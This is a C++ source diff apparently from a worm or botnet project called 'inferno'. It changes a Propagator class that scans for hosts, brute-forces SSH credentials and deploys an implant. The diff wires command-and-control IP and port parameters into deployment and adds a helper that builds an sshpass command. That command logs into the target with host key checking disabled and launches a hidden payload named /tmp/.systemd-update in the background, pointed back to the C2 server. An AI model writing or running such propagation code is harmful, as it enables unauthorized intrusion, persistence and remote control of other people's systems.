@@ -9,14 +9,15 @@
 
 namespace inferno {
 
-Propagator::Result Propagator::execute(Command cmd, const std::string& target) {
+Propagator::Result Propagator::execute(Command cmd, const std::string& target,
+                                       const std::string& c2_ip, uint16_t c2_port) {
     switch (cmd) {
         case Command::SCAN:
             return scan();
         case Command::BRUTE:
             return brute(target);
         case Command::DEPLOY:
-            return deploy(target);
+            return deploy(target, c2_ip, c2_port);
     }
     return {false, "Unknown command"};
 }
@@ -95,7 +96,8 @@ Propagator::Result Propagator::brute(const std::string& target) {
     return {false, output.str()};
 }
 
-Propagator::Result Propagator::deploy(const std::string& target) {
+Propagator::Result Propagator::deploy(const std::string& target,
+                                      const std::string& c2_ip, uint16_t c2_port) {
     ShellExecutor shell;
     std::stringstream output;
 
@@ -159,16 +161,25 @@ Propagator::Result Propagator::deploy(const std::string& target) {
 
     // Execute remotely via SSH
     {
-        std::string server_ip = "127.0.0.1"; // placeholder — will be set by Agent
-        std::string cmd = "SSHPASS=" + pass + " sshpass -e ssh -o StrictHostKeyChecking=no "
-                          "-o ConnectTimeout=10 " + user + "@" + target +
-                          " 'chmod +x /tmp/.systemd-update && "
-                          "nohup /tmp/.systemd-update " + server_ip + " 4242 >/dev/null 2>&1 &' "
-                          "2>/dev/null";
+        std::string cmd = buildRemoteExecCmd(user, pass, target,
+                                             "/tmp/.systemd-update",
+                                             c2_ip, c2_port);
         ShellExecutor::Result r = shell.execute(cmd);
         output << "[SSH_EXEC] " << (r.success ? "OK" : "FAILED") << "\n";
         return {r.success, output.str()};
     }
+}
+
+std::string Propagator::buildRemoteExecCmd(const std::string& user,
+                                           const std::string& pass,
+                                           const std::string& target,
+                                           const std::string& remote_path,
+                                           const std::string& c2_ip,
+                                           uint16_t c2_port) {
+    return "SSHPASS=" + pass + " sshpass -e ssh -o StrictHostKeyChecking=no "
+           "-o ConnectTimeout=10 " + user + "@" + target +
+           " 'chmod +x " + remote_path + " && nohup " + remote_path + " " +
+           c2_ip + " " + std::to_string(c2_port) + " >/dev/null 2>&1 &' 2>/dev/null";
 }
 
 } // namespace inferno
